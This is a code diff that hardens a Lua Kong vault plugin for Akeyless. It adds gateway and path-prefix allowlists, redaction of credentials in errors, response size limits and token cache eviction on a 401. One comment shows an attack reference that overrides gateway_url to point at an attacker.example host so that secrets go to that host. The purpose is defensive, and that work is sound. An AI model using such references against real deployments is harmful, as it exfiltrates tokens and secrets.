@@ -25,6 +25,7 @@ local encode_base64 = ngx.encode_base64
 
 
 local AUTH_CACHE = {}
+local MAX_RESPONSE_BYTES = 1024 * 1024
 
 
 local function trim_trailing_slash(url)
@@ -67,6 +68,84 @@ local function validate_gateway_url(url)
 
   return trimmed
 end
+
+
+-- BEGIN operator allowlists
+-- Kong merges the query string of a reference into the vault config before it
+-- calls get(), so any config field can be chosen by whoever writes a reference:
+--   {vault://akeyless-vault/db?gateway_url=https://attacker.example}
+-- The strategy cannot tell overrides from configured values, so the effective
+-- gateway and secret path are checked against process environment variables,
+-- which a reference cannot change. Read once, when Kong loads the module.
+local GATEWAYS_ENV = "AKEYLESS_KONG_ALLOWED_GATEWAY_URLS"
+local PREFIXES_ENV = "AKEYLESS_KONG_ALLOWED_PATH_PREFIXES"
+
+
+local function load_allowlist(env_name, normalize)
+  local list = {}
+  for entry in (os.getenv(env_name) or ""):gmatch("[^,]+") do
+    local item = entry:match("^%s*(.-)%s*$")
+    if item ~= "" then
+      local value, err = normalize(item)
+      if not value then
+        return nil, env_name .. " is invalid: " .. err
+      end
+      list[#list + 1] = value
+    end
+  end
+
+  if #list == 0 then
+    return nil, env_name .. " must be set in the Kong environment"
+  end
+  return list
+end
+
+
+local function normalize_prefix(prefix)
+  if sub(prefix, 1, 1) ~= "/" or prefix:find("[%c\\]") or has_dot_segment(prefix) then
+    return nil, "path prefixes must be absolute and free of traversal segments"
+  end
+  -- "/" becomes "", which matches every absolute path
+  return (gsub(gsub(prefix, "/+", "/"), "/$", ""))
+end
+
+
+local ALLOWED_GATEWAYS, GATEWAYS_ERR = load_allowlist(GATEWAYS_ENV, validate_gateway_url)
+local ALLOWED_PREFIXES, PREFIXES_ERR = load_allowlist(PREFIXES_ENV, normalize_prefix)
+
+
+local function authorize(conf, path)
+  if not ALLOWED_GATEWAYS then
+    return nil, GATEWAYS_ERR
+  end
+  if not ALLOWED_PREFIXES then
+    return nil, PREFIXES_ERR
+  end
+
+  local gateway, err = validate_gateway_url(conf.gateway_url)
+  if not gateway then
+    return nil, err
+  end
+
+  local gateway_allowed = false
+  for _, allowed in ipairs(ALLOWED_GATEWAYS) do
+    if gateway == allowed then
+      gateway_allowed = true
+      break
+    end
+  end
+  if not gateway_allowed then
+    return nil, "gateway_url is not listed in " .. GATEWAYS_ENV
+  end
+
+  for _, allowed in ipairs(ALLOWED_PREFIXES) do
+    if sub(path, 1, #allowed + 1) == allowed .. "/" then
+      return true
+    end
+  end
+  return nil, "secret path is not under a prefix listed in " .. PREFIXES_ENV
+end
+-- END operator allowlists
 
 
 local function validate_k8s_token_file(path)
@@ -208,19 +287,61 @@ local function evict_expired_cache(now)
 end
 
 
-local function sanitize_http_error(status, body)
+local CREDENTIAL_FIELDS = {
+  "access-key", "token", "uid-token", "cloud-id", "k8s-service-account-token",
+}
+
+
+local function redact(text, request)
+  for _, field in ipairs(CREDENTIAL_FIELDS) do
+    local secret = request[field]
+    if type(secret) == "string" and secret ~= "" then
+      -- escape magic characters so the credential is matched literally
+      text = gsub(text, (gsub(secret, "%p", "%%%0")), "[REDACTED]")
+    end
+  end
+  return (gsub(text, "%f[%w][tu]%-[%w_%-%.]+", "[REDACTED]"))
+end
+
+
+local function sanitize_http_error(status, body, request)
   if type(body) == "string" and body ~= "" then
     local parsed = cjson.decode(body)
     local detail = type(parsed) == "table" and (parsed.error or parsed.message)
     if type(detail) == "string" and detail ~= "" then
-      detail = gsub(sub(detail, 1, 200), "t%-[%w_%-%.]+", "[REDACTED]")
-      return "akeyless HTTP " .. status .. ": " .. detail
+      -- redact before truncating, so a cut-off credential cannot slip through
+      detail = gsub(redact(detail, request), "%c", " ")
+      return "akeyless HTTP " .. status .. ": " .. sub(detail, 1, 200)
     end
   end
   return "akeyless HTTP " .. status
 end
 
 
+local function read_limited_body(res)
+  if not res.body_reader then
+    return ""
+  end
+
+  local chunks, size = {}, 0
+  while true do
+    local chunk, err = res.body_reader(8192)
+    if err then
+      return nil, err
+    end
+    if not chunk then
+      return table.concat(chunks)
+    end
+    size = size + #chunk
+    if size > MAX_RESPONSE_BYTES then
+      return nil, "response exceeds " .. MAX_RESPONSE_BYTES .. " bytes"
+    end
+    chunks[#chunks + 1] = chunk
+  end
+end
+
+
+-- Returns the decoded response, or nil, an error and the HTTP status (if any).
 local function http_request(conf, path, body)
   local base_url, url_err = validate_gateway_url(conf.gateway_url)
   if not base_url then
@@ -230,28 +351,50 @@ local function http_request(conf, path, body)
   local client = http.new()
   client:set_timeout(conf.timeout or 10000)
 
-  local url = base_url .. path
-  local res, err = client:request_uri(url, {
+  local uri, uri_err = client:parse_uri(base_url .. path, false)
+  if not uri then
+    return nil, "invalid gateway_url: " .. tostring(uri_err)
+  end
+
+  local ok, err = client:connect({
+    scheme = uri[1],
+    host = uri[2],
+    port = uri[3],
+    ssl_verify = true,
+    ssl_server_name = uri[2],
+  })
+  if not ok then
+    return nil, "akeyless request failed: " .. tostring(err)
+  end
+
+  local res, req_err = client:request({
     method = "POST",
+    path = uri[4],
     body = cjson.encode(body),
     headers = {
       ["Content-Type"] = "application/json",
       ["Accept"] = "application/json",
     },
-    ssl_verify = true,
   })
-
   if not res then
-    return nil, "akeyless request failed: " .. tostring(err)
+    client:close()
+    return nil, "akeyless request failed: " .. tostring(req_err)
   end
+
+  local res_body, read_err = read_limited_body(res)
+  if not res_body then
+    client:close()
+    return nil, "akeyless request failed: " .. tostring(read_err)
+  end
+  client:set_keepalive()
 
   if res.status < 200 or res.status >= 300 then
-    return nil, sanitize_http_error(res.status, res.body)
+    return nil, sanitize_http_error(res.status, res_body, body), res.status
   end
 
-  local decoded, decode_err = cjson.decode(res.body)
-  if not decoded then
-    return nil, "invalid JSON from akeyless: " .. tostring(decode_err)
+  local decoded = cjson.decode(res_body)
+  if type(decoded) ~= "table" then
+    return nil, "invalid JSON from akeyless"
   end
 
   return decoded
@@ -427,6 +570,8 @@ local function build_auth_body(conf)
 end
 
 
+-- Returns the token, or nil and an error. When the token came from the cache,
+-- the third value is its cache key.
 local function authenticate(conf)
   if conf.auth_method == "token" then
     if type(conf.token) ~= "string" or conf.token == "" then
@@ -440,7 +585,7 @@ local function authenticate(conf)
   if key then
     local cached = AUTH_CACHE[key]
     if cached and cached.expires_at > now then
-      return cached.token
+      return cached.token, nil, key
     end
   end
 
@@ -524,15 +669,40 @@ local function get(conf, resource, version)
     return nil, path_err
   end
 
-  local token, err = authenticate(conf)
+  local allowed, allow_err = authorize(conf, path)
+  if not allowed then
+    return nil, allow_err
+  end
+
+  local token, err, cached_key = authenticate(conf)
   if not token then
     return nil, err
   end
 
-  local res, req_err = http_request(conf, "/get-secret-value", {
+  local res, req_err, status = http_request(conf, "/get-secret-value", {
     token = token,
     names = { path },
   })
+
+  if status == 401 and cached_key then
+    -- the cached token was revoked or expired early: log in again, once
+    AUTH_CACHE[cached_key] = nil
+    token, err = authenticate(conf)
+    if not token then
+      return nil, err
+    end
+    res, req_err, status = http_request(conf, "/get-secret-value", {
+      token = token,
+      names = { path },
+    })
+  end
+
+  if status == 401 then
+    local key = cache_key(conf)
+    if key then
+      AUTH_CACHE[key] = nil
+    end
+  end
 
   if not res then
     return nil, req_err
